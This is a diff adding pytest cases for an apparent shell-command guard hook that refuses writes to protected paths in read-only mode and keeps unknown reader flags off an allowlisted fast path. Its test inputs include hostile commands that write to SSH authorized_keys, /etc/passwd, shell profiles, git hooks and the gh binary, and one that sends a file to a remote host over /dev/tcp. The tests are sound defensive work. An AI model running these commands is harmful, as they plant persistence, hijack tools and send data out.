@@ -452,6 +452,70 @@ def test_read_only_refusal_names_the_rule(command, rule):
     assert msg.startswith(hook.READ_ONLY_MESSAGE) and f"Rule: {rule}" in msg
 
 
+# --- Orion, PR #4364 r1 Q1/Q2/Q4: protected writes are refused; no redirect reaches the fast path; reader flags
+# are default-deny --------------------------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize("command, target", [
+    ("cat notes.md > /usr/local/bin/gh", "/usr/local/bin/gh"),
+    ("tail -n 5 notes.md > .git/hooks/pre-commit", ".git/hooks/pre-commit"),
+    ("head -1 x > /root/.ssh/authorized_keys", "/root/.ssh/authorized_keys"),
+    ("grep x f > /root/.bashrc", "/root/.bashrc"),
+    ("cat a 2>&1 > /usr/local/bin/gh", "/usr/local/bin/gh"),
+    ("cat x>/etc/passwd", "/etc/passwd"),
+    ("echo hi | tee -a /usr/local/sbin/gh", "/usr/local/sbin/gh"),     # a PATH dir: a gh there could shadow the shim
+    ("cp /tmp/x /app/orion/fcc/mesh_edge_hook.py", "/app/orion/fcc/mesh_edge_hook.py"),   # this hook's own code
+    ("install -m 755 /tmp/x /usr/bin/gh", "/usr/bin/gh"),
+    ("sed -i s/a/b/ scripts/gh_shim.sh", "scripts/gh_shim.sh"),
+    ("dd if=x of=/usr/bin/gh.real", "/usr/bin/gh.real"),
+    ("chmod +x .git/hooks/pre-push", ".git/hooks/pre-push"),
+    ("cat x > /dev/tcp/1.2.3.4/9", "/dev/tcp/1.2.3.4/9"),
+    ('echo x >"$HOME/y"', "$HOME/y"),
+    ("grep x f\ncat y > ~/.profile", "~/.profile"),
+])
+def test_read_only_refuses_a_write_to_a_protected_path(command, target):
+    msg = hook.decide(_bash(command), guard_loader=lambda: GUARD, gh_read_only=True)
+    assert msg is not None and f"Rule: write to a protected path: {target} " in msg, msg
+    # Normal turns are not changed by this rule.
+    assert hook.decide(_bash(command), guard_loader=lambda: GUARD) is None
+
+
+@pytest.mark.parametrize("command", [
+    "grep x f > /tmp/notes.md",
+    "echo x >> notes.md",
+    "cp orion/fcc/mesh_edge_hook.py /tmp/hook.py",    # reading the hook is fine; only the last cp arg is written
+    "sed -n 1p scripts/gh_shim.sh",
+    "gh pr view 1 > /tmp/pr.txt",
+    "ls 2>/dev/null >&2",
+    "cat > /tmp/n.md <<'EOF'\nhello\nEOF",
+])
+def test_read_only_allows_ordinary_writes(command):
+    assert hook.read_only_reason(command) is None, command
+
+
+@pytest.mark.parametrize("command", [
+    "grep x f 2>&1 >out.txt", "cat a 2>&1 > /usr/local/bin/gh", "grep '>' f", "grep x f >| out",
+])
+def test_no_redirect_reaches_the_fast_path(command):
+    assert not hook._reads_text_only(command), command
+
+
+@pytest.mark.parametrize("command", [
+    "wc --files0-from=- x", "rg --some-future-flag x .", "grep -f patterns.txt x", "tail -f log",
+    "rg -nz x .", "rg --pre=cat x .", "ls --hyperlink x",
+])
+def test_reader_flags_are_default_deny(command):
+    assert not hook._reads_text_only(command), command
+
+
+@pytest.mark.parametrize("command", [
+    "grep -rn x orion/fcc", "rg -n --glob '*.py' x .", "head -n5 f", "tail -20 f", "grep -A3 -B 2 x f",
+    "wc -l f", "rg -n -- --pre f",      # after -- a word is an argument, not a flag
+])
+def test_reader_flags_on_the_allowlist_keep_the_fast_path(command):
+    assert hook._reads_text_only(command), command
+
+
 def test_without_the_flag_a_clean_write_still_passes():
     assert hook.decide(_bash("gh pr comment 12 --body hello"), guard_loader=lambda: GUARD) is None
 
